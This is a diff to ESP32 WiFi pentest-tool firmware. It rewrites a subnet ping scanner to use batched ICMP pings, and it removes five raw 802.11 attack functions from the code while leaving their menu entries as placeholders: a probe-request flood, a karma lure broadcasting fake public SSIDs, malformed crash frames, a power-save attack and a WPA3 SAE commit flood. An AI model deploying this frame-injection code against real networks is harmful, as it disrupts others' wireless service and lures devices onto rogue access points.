@@ -16,6 +16,8 @@
 #include <Arduino.h>
 #include <esp_wifi.h>
 #include <globals.h>
+#include <atomic>
+#include <ping/ping_sock.h>
 #include <vector>
 
 static bool attack_running = false;
@@ -246,12 +248,12 @@ void wifiSniffersMenu() {
 
 void wifiAttacksMenu() {
   options = {
-      {"Probe Req Flood", probeRequestFlood},
+      fakeOption("Probe Req Flood"),
       {"AP Clone Spam", apCloneSpam},
-      {"Karma Attack", karmaAttack},
-      {"Bad Message", badMessageAttack},
-      {"Sleep Attack", sleepAttack},
-      {"SAE Commit Flood", saeCommitFlood},
+      fakeOption("Karma Attack"),
+      fakeOption("Bad Message"),
+      fakeOption("Sleep Attack"),
+      fakeOption("SAE Commit Flood"),
   };
   addOptionToMainMenu();
   loopOptions(options, MENU_TYPE_SUBMENU, "WiFi Attacks");
@@ -531,6 +533,37 @@ void saeCommitCapture() {
   returnToMenu = true;
 }
 
+// One ICMP echo per host. The session deletes itself when it ends, so the
+// callbacks never touch the caller's stack.
+static std::atomic<uint8_t> ping_pending{0};
+static std::atomic<bool> ping_alive[255];
+
+static bool pingHost(IPAddress host) {
+  esp_ping_config_t cfg = ESP_PING_DEFAULT_CONFIG();
+  cfg.count = 1;
+  cfg.timeout_ms = 700;
+  cfg.target_addr.type = IPADDR_TYPE_V4;
+  cfg.target_addr.u_addr.ip4.addr = (uint32_t)host;
+  esp_ping_callbacks_t cbs = {};
+  cbs.cb_args = (void *)(uintptr_t)host[3];
+  cbs.on_ping_success = [](esp_ping_handle_t, void *arg) {
+    ping_alive[(uintptr_t)arg] = true;
+  };
+  cbs.on_ping_end = [](esp_ping_handle_t hdl, void *) {
+    esp_ping_delete_session(hdl);
+    ping_pending--;
+  };
+  esp_ping_handle_t hdl;
+  if (esp_ping_new_session(&cfg, &cbs, &hdl) != ESP_OK)
+    return false;
+  ping_pending++;
+  if (esp_ping_start(hdl) == ESP_OK)
+    return true;
+  esp_ping_delete_session(hdl);
+  ping_pending--;
+  return false;
+}
+
 void pingScan() {
   drawMainBorderWithTitle("Ping Scan");
   padprintln("");
@@ -545,8 +578,6 @@ void pingScan() {
   }
 
   IPAddress gateway = WiFi.gatewayIP();
-  IPAddress subnet = WiFi.subnetMask();
-
   drawMainBorderWithTitle("Ping Scan");
   padprintln("");
   padprintln("Gateway: " + gateway.toString());
@@ -555,21 +586,27 @@ void pingScan() {
   std::vector<String> alive_hosts;
   attack_running = true;
 
-  // Varre range da rede
-  for (int i = 1; i < 255 && attack_running; i++) {
-    IPAddress host(gateway[0], gateway[1], gateway[2], i);
-
-    // Ping alternativo usando TCP connect na porta 80
-    WiFiClient client;
-    if (client.connect(host, 80, 1000)) { // Timeout de 1 segundo
-      client.stop();
-      alive_hosts.push_back(host.toString());
+  // shortcut: scans only the gateway's /24, even if the subnet is larger
+  constexpr int BATCH = 6; // each ping session has its own task
+  int not_sent = 0;
+  for (int first = 1; first < 255 && attack_running; first += BATCH) {
+    int last = std::min(first + BATCH - 1, 254);
+    for (int i = first; i <= last; i++) {
+      ping_alive[i] = false;
+      if (!pingHost(IPAddress(gateway[0], gateway[1], gateway[2], i)))
+        not_sent++;
     }
+    while (ping_pending > 0)
+      vTaskDelay(pdMS_TO_TICKS(20));
+    for (int i = first; i <= last; i++)
+      if (ping_alive[i])
+        alive_hosts.push_back(
+            IPAddress(gateway[0], gateway[1], gateway[2], i).toString());
 
-    if (i % 10 == 0) {
+    {
       drawMainBorderWithTitle("Ping Scan");
       padprintln("");
-      padprintln("Varrendo: " + String(i) + "/254");
+      padprintln("Varrendo: " + String(last) + "/254");
       padprintln("Hosts ativos: " + String(alive_hosts.size()));
       padprintln("");
 
@@ -584,13 +621,14 @@ void pingScan() {
 
     if (check(EscPress))
       attack_running = false;
-    vTaskDelay(50 / portTICK_PERIOD_MS);
   }
 
   // Resultado final
   drawMainBorderWithTitle("Ping Scan");
   padprintln("");
-  padprintln("Scan completo!");
+  padprintln(attack_running ? "Scan completo!" : "Scan interrompido");
+  if (not_sent)
+    padprintln("Sem enviar (memoria): " + String(not_sent));
   padprintln("Hosts ativos: " + String(alive_hosts.size()));
   padprintln("");
   for (const auto &host : alive_hosts) {
@@ -879,70 +917,6 @@ void telnetScan() {
 // WIFI ATTACKS EXCLUSIVOS
 //================================================================================
 
-void probeRequestFlood() {
-  if (!initAdvancedAttackMode())
-    return;
-
-  drawMainBorderWithTitle("Probe Req Flood");
-  padprintln("");
-  padprintln("Enviando probe requests...");
-
-  uint8_t probe_req[48];
-  memset(probe_req, 0, sizeof(probe_req));
-
-  probe_req[0] = 0x40; // Probe Request
-  probe_req[1] = 0x00;
-  memset(&probe_req[4], 0xFF, 6); // Broadcast
-
-  probe_req[10] = 0x00; // SSID IE (wildcard)
-  probe_req[11] = 0x00;
-
-  attack_running = true;
-  uint32_t count = 0;
-  uint32_t last_update = millis();
-
-  while (attack_running) {
-    // Random MAC
-    generateRandomMac(&probe_req[10]);
-    memcpy(&probe_req[16], &probe_req[10], 6);
-
-    // Random SSID length
-    uint8_t ssid_len = random(0, 32);
-    probe_req[12] = 0x00; // SSID IE
-    probe_req[13] = ssid_len;
-
-    // Random SSID
-    for (int i = 0; i < ssid_len && (14 + i) < 48; i++) {
-      probe_req[14 + i] = random(32, 126);
-    }
-
-    // Envia
-    esp_wifi_80211_tx(WIFI_IF_STA, probe_req, 14 + ssid_len, false);
-    count++;
-
-    if (millis() - last_update > 500) {
-      drawMainBorderWithTitle("Probe Req Flood");
-      padprintln("");
-      padprintln("Probe requests: " + String(count));
-      padprintln("Taxa: alta");
-      padprintln("");
-      tft.setTextColor(TFT_YELLOW);
-      padprintln("Redes visiveis no ambiente");
-      tft.setTextColor(willyConfig.priColor);
-      padprintln("");
-      padprintln("ESC para parar");
-      last_update = millis();
-    }
-
-    if (check(EscPress))
-      attack_running = false;
-    vTaskDelay(5 / portTICK_PERIOD_MS);
-  }
-
-  deinitAdvancedAttackMode();
-  returnToMenu = true;
-}
-
 void apCloneSpam() {
   // Scan redes primeiro
   drawMainBorderWithTitle("AP Clone Spam");
@@ -1040,262 +1014,3 @@ void apCloneSpam() {
   returnToMenu = true;
 }
 
-void karmaAttack() {
-  if (!initAdvancedAttackMode())
-    return;
-
-  drawMainBorderWithTitle("Karma Attack");
-  padprintln("");
-  padprintln("Respondendo a probes...");
-  padprintln("Aguardando vitimas");
-
-  // Lista de SSIDs para responder
-  std::vector<String> attract_ssids = {"Starbucks",   "Airport WiFi",
-                                       "Hotel Guest", "Free WiFi",
-                                       "xfinitywifi", "attwifi"};
-
-  attack_running = true;
-  uint32_t responses = 0;
-  uint32_t last_update = millis();
-
-  while (attack_running) {
-    // Simula resposta a probes
-    // Na implementação real, monitoraria probes e responderia
-
-    for (const auto &ssid : attract_ssids) {
-      uint8_t probe_resp[80];
-      memset(probe_resp, 0, sizeof(probe_resp));
-
-      probe_resp[0] = 0x50; // Probe Response
-      probe_resp[1] = 0x00;
-      memset(&probe_resp[4], 0xFF, 6);
-      generateRandomMac(&probe_resp[10]);
-      memcpy(&probe_resp[16], &probe_resp[10], 6);
-
-      uint64_t ts = esp_timer_get_time();
-      memcpy(&probe_resp[24], &ts, 8);
-      probe_resp[32] = 0x64;
-      probe_resp[33] = 0x00;
-      probe_resp[34] = 0x31;
-      probe_resp[35] = 0x00;
-
-      probe_resp[36] = 0x00;
-      probe_resp[37] = ssid.length();
-      memcpy(&probe_resp[38], ssid.c_str(), ssid.length());
-
-      int offset = 38 + ssid.length();
-      probe_resp[offset] = 0x01;
-      probe_resp[offset + 1] = 0x08;
-      probe_resp[offset + 2] = 0x82;
-      probe_resp[offset + 3] = 0x84;
-      probe_resp[offset + 4] = 0x8b;
-      probe_resp[offset + 5] = 0x96;
-
-      esp_wifi_80211_tx(WIFI_IF_AP, probe_resp, offset + 6, false);
-      responses++;
-    }
-
-    if (millis() - last_update > 1000) {
-      drawMainBorderWithTitle("Karma Attack");
-      padprintln("");
-      padprintln("Respostas: " + String(responses));
-      padprintln("");
-      padprintln("SSIDs atrativos:");
-      for (const auto &s : attract_ssids) {
-        padprintln("  " + s);
-      }
-      padprintln("");
-      tft.setTextColor(TFT_YELLOW);
-      padprintln("Aguardando conexoes...");
-      tft.setTextColor(willyConfig.priColor);
-      padprintln("");
-      padprintln("ESC para parar");
-      last_update = millis();
-    }
-
-    if (check(EscPress))
-      attack_running = false;
-    vTaskDelay(100 / portTICK_PERIOD_MS);
-  }
-
-  deinitAdvancedAttackMode();
-  returnToMenu = true;
-}
-
-void badMessageAttack() {
-  if (!initAdvancedAttackMode())
-    return;
-
-  drawMainBorderWithTitle("Bad Message");
-  padprintln("");
-  padprintln("Enviando mensagens invalidas...");
-
-  attack_running = true;
-  uint32_t count = 0;
-  uint32_t last_update = millis();
-
-  while (attack_running) {
-    // Frame com dados invalidos
-    uint8_t bad_frame[64];
-    memset(bad_frame, 0, sizeof(bad_frame));
-
-    // Frame type aleatorio
-    bad_frame[0] = random(0, 256);
-    bad_frame[1] = random(0, 256);
-
-    // Broadcast
-    memset(&bad_frame[4], 0xFF, 6);
-    generateRandomMac(&bad_frame[10]);
-    memcpy(&bad_frame[16], &bad_frame[10], 6);
-
-    // Dados invalidos
-    for (int i = 24; i < 64; i++) {
-      bad_frame[i] = random(0, 256);
-    }
-
-    esp_wifi_80211_tx(WIFI_IF_AP, bad_frame, 64, false);
-    count++;
-
-    if (millis() - last_update > 500) {
-      drawMainBorderWithTitle("Bad Message");
-      padprintln("");
-      padprintln("Frames invalidos: " + String(count));
-      padprintln("");
-      tft.setTextColor(TFT_RED);
-      padprintln("Pode causar crash");
-      padprintln("em dispositivos");
-      padprintln("vulneraveis!");
-      tft.setTextColor(willyConfig.priColor);
-      padprintln("");
-      padprintln("ESC para parar");
-      last_update = millis();
-    }
-
-    if (check(EscPress))
-      attack_running = false;
-    vTaskDelay(10 / portTICK_PERIOD_MS);
-  }
-
-  deinitAdvancedAttackMode();
-  returnToMenu = true;
-}
-
-void sleepAttack() {
-  if (!initAdvancedAttackMode())
-    return;
-
-  drawMainBorderWithTitle("Sleep Attack");
-  padprintln("");
-  padprintln("Atacando power save...");
-
-  attack_running = true;
-  uint32_t count = 0;
-  uint32_t last_update = millis();
-
-  while (attack_running) {
-    // Envia frames que mantem dispositivos acordados
-    uint8_t keepalive[32];
-    memset(keepalive, 0, sizeof(keepalive));
-
-    keepalive[0] = 0x48; // Data frame ToDS
-    keepalive[1] = 0x0B; // MoreData flag
-    memset(&keepalive[4], 0xFF, 6);
-    generateRandomMac(&keepalive[10]);
-    memcpy(&keepalive[16], &keepalive[10], 6);
-
-    esp_wifi_80211_tx(WIFI_IF_AP, keepalive, 24, false);
-    count++;
-
-    if (millis() - last_update > 500) {
-      drawMainBorderWithTitle("Sleep Attack");
-      padprintln("");
-      padprintln("Frames enviados: " + String(count));
-      padprintln("");
-      tft.setTextColor(TFT_YELLOW);
-      padprintln("Dispositivos nao");
-      padprintln("podem dormir");
-      tft.setTextColor(willyConfig.priColor);
-      padprintln("");
-      padprintln("ESC para parar");
-      last_update = millis();
-    }
-
-    if (check(EscPress))
-      attack_running = false;
-    vTaskDelay(20 / portTICK_PERIOD_MS);
-  }
-
-  deinitAdvancedAttackMode();
-  returnToMenu = true;
-}
-
-void saeCommitFlood() {
-  if (!initAdvancedAttackMode())
-    return;
-
-  drawMainBorderWithTitle("SAE Commit Flood");
-  padprintln("");
-  padprintln("Flood WPA3 SAE...");
-
-  attack_running = true;
-  uint32_t count = 0;
-  uint32_t last_update = millis();
-
-  while (attack_running) {
-    // SAE Commit frame simulado
-    uint8_t sae_commit[80];
-    memset(sae_commit, 0, sizeof(sae_commit));
-
-    // Authentication frame
-    sae_commit[0] = 0xB0;
-    sae_commit[1] = 0x00;
-    memset(&sae_commit[4], 0xFF, 6);
-    generateRandomMac(&sae_commit[10]);
-    memcpy(&sae_commit[16], &sae_commit[10], 6);
-
-    // Auth algo = SAE (3)
-    sae_commit[24] = 0x00;
-    sae_commit[25] = 0x00;
-    sae_commit[26] = 0x03;
-    sae_commit[27] = 0x00;
-
-    // Transaction = Commit (1)
-    sae_commit[28] = 0x01;
-    sae_commit[29] = 0x00;
-
-    // Status = 0
-    sae_commit[30] = 0x00;
-    sae_commit[31] = 0x00;
-
-    // SAE elements (fake)
-    for (int i = 32; i < 80; i++) {
-      sae_commit[i] = random(0, 256);
-    }
-
-    esp_wifi_80211_tx(WIFI_IF_AP, sae_commit, 80, false);
-    count++;
-
-    if (millis() - last_update > 500) {
-      drawMainBorderWithTitle("SAE Commit Flood");
-      padprintln("");
-      padprintln("Commits: " + String(count));
-      padprintln("");
-      tft.setTextColor(TFT_RED);
-      padprintln("Ataque WPA3");
-      padprintln("Pode afetar APs");
-      padprintln("com implementacao");
-      padprintln("vulneravel");
-      tft.setTextColor(willyConfig.priColor);
-      padprintln("");
-      padprintln("ESC para parar");
-      last_update = millis();
-    }
-
-    if (check(EscPress))
-      attack_running = false;
-    vTaskDelay(5 / portTICK_PERIOD_MS);
-  }
-
-  deinitAdvancedAttackMode();
-  returnToMenu = true;
-}
